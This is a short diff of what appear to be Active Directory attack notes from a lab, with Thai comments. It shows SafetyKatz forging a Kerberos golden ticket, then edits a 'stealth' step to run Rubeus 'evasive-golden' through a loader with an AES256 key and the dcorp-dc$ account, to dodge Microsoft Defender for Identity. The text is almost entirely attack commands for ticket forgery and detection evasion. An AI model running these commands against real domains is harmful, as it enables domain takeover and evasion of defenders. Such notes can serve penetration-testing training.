@@ -37,7 +37,7 @@ C:\AD\Tools\Loader.exe -path C:\AD\Tools\SafetyKatz.exe -args "kerberos::golden
   /ptt" "exit"
 
 # Step 2 (Stealth) - ใช้ Rubeus แอบเป็น DC แทน หลบ MDI
-Rubeus.exe golden 
+C:\AD\Tools\Loader.exe -path C:\AD\Tools\Rubeus.exe -args evasive-golden 
   /aes256:154cb6624b1d859f7080a6615adc488f09f92843879b3d914cbcb5a8c3cda848
   /user:dcorp-dc$
   /id:1000
